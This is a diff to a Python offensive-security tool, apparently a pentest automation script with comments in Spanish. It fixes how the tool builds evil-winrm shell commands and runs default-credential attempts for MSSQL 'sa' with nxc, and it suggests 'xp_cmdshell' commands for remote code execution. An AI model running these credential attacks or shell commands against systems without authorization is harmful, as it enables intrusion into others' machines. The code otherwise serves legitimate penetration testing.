@@ -1735,6 +1735,11 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
     np = (np or "").lower()
     if np == "winrm":
         auth = f"-H {hv}" if is_hash else f"-p {sec}"
+        # 5986 es WinRM sobre HTTPS (evil-winrm necesita '-S'); cualquier OTRO puerto no-estándar
+        # va con '-P' (mismo patrón que fp_winrm, que YA lo hacía bien en su propio next-step —
+        # aquí, el de la credencial YA CONFIRMADA, se ignoraba el puerto real).
+        _wp = port or 5985
+        _ew_extra = " -S" if _wp == 5986 else (f" -P {_wp}" if _wp != 5985 else "")
         if use_krb:
             dom = domain or "DOMINIO"
             target = dc_host or ip
@@ -1742,10 +1747,10 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
                        else f"impacket-getTGT {dom}/{uq}:{_url_sec(secret)}")
             return (f"{tgt_cmd}   # si falla con KRB_AP_ERR_SKEW (reloj desincronizado): sudo ntpdate {ip}\n"
                     f"export KRB5CCNAME={u}.ccache\n"
-                    f"evil-winrm -i {target} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
+                    f"evil-winrm -i {target}{_ew_extra} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
                     "lee el ticket de KRB5CCNAME (ya exportado; vale en todas sus versiones) y el principal "
                     "sale del ticket (NTLM restringido en el DC y nxc winrm no habla Kerberos)")
-        return f"evil-winrm -i {ip} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
+        return f"evil-winrm -i {ip}{_ew_extra} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
     if np == "smb":
         if use_krb:
             auth = f"-H {hv}" if is_hash else f"-p {sec}"
@@ -13701,7 +13706,7 @@ def _pwn_clause(proto):
 
 
 # ── Probadores por protocolo ──
-def _cc_nxc(res, nxc, nxc_proto, ip, creds, port=None, domain=None):
+def _cc_nxc(res, nxc, nxc_proto, ip, creds, port=None, domain=None, local_auth=False):
     """Prueba pares usuario/contraseña por defecto con nxc (1 intento por par) y los
     confirma con la marca [+]/(Pwn3d!) de nxc. Devuelve el primer par que entra, o None.
     Las identidades anónimas (null/guest sin contraseña) se marcan 'media'; una
@@ -13714,11 +13719,22 @@ def _cc_nxc(res, nxc, nxc_proto, ip, creds, port=None, domain=None):
     un Samba/Windows suelto) se rechaza con STATUS_LOGON_FAILURE por ese domain equivocado — la
     MISMA credencial con '-d WORKGROUP' sí entra. Se pasa (ver netbios_workgroup, calculado una
     vez en creds_check) solo para los protocolos con autenticación NTLM real (_PWN_IS_ADMIN) —
-    ftp/ssh/vnc/… no tienen concepto de 'domain' y pasarlo ahí sería un flag desconocido."""
+    ftp/ssh/vnc/… no tienen concepto de 'domain' y pasarlo ahí sería un flag desconocido.
+
+    `local_auth`: para credenciales que son SIEMPRE cuentas LOCALES del propio servicio, nunca
+    de dominio ('sa' en MSSQL es el caso real que lo motivó — ver cc_mssql/DEFAULT_CREDS['mssql']).
+    nxc/mssql.py hace 'conn.login(..., not self.args.local_auth)' (confirmado en el código fuente
+    real): SIN '--local-auth' autentica 'sa' como Windows auth (DOMINIO\\sa), que NUNCA puede
+    entrar con una cuenta SQL nativa — las 4 contraseñas por defecto de 'sa' jamás se probaban de
+    verdad. Con local_auth=True se añade '--local-auth' (mismo _NXC_LOCAL_AUTH_PROTOS que
+    _creds_enum) y se omite '-d': ambos expresan lo mismo (auth local, no de dominio) y nxc no
+    necesita el domain NTLM en ese camino."""
     hit = None
     for u, p, lbl in creds:
         cmd = [nxc, nxc_proto, ip, "-u", u, "-p", p]
-        if domain and nxc_proto in _PWN_IS_ADMIN:
+        if local_auth and nxc_proto in _NXC_LOCAL_AUTH_PROTOS:
+            cmd.append("--local-auth")
+        elif domain and nxc_proto in _PWN_IS_ADMIN:
             cmd += ["-d", domain]
         dp = _NXC_DEFAULT_PORT.get(nxc_proto)
         if port and dp and port != dp:
@@ -14323,9 +14339,16 @@ def cc_mssql(ip, ports, deep, domain=None):
     nxc = nxc_bin()
     if nxc:
         for p in ports:
-            hit = _cc_nxc(res, nxc, "mssql", ip, DEFAULT_CREDS["mssql"], port=p["port"], domain=domain)
+            # local_auth=True: TODAS las credenciales de DEFAULT_CREDS['mssql'] son 'sa' (login SQL
+            # nativo, nunca de dominio) — sin '--local-auth' nxc la autentica como Windows auth
+            # (DOMINIO\sa) y ninguna de las 4 contraseñas por defecto entraba nunca (mismo fix que
+            # ya tenía fp_mssql para su propio intento de 'sa', ver ahí). Ver _cc_nxc.
+            hit = _cc_nxc(res, nxc, "mssql", ip, DEFAULT_CREDS["mssql"], port=p["port"], domain=domain, local_auth=True)
             if hit:
-                res["next"].append(f"nxc mssql {ip} -u {hit[0] or 'USER'} -p '{hit[1]}' -x whoami   # si xp_cmdshell está activo → RCE")
+                # Puerto real (instancia nombrada ≠ 1433) y '--local-auth' (igual que el intento de
+                # arriba) en el comando sugerido — antes ambos se ignoraban.
+                _mp = f" --port {p['port']}" if p["port"] != _NXC_DEFAULT_PORT["mssql"] else ""
+                res["next"].append(f"nxc mssql {ip}{_mp} -u {hit[0] or 'USER'} -p '{hit[1]}' --local-auth -x whoami   # si xp_cmdshell está activo → RCE")
                 _db_enum(res, "mssql", ip, p["port"], hit[0] or "sa", hit[1], None)   # BBDD/tablas + impersonación/linked/sysadmin
     else:
         res["missing"].append("nxc/netexec")
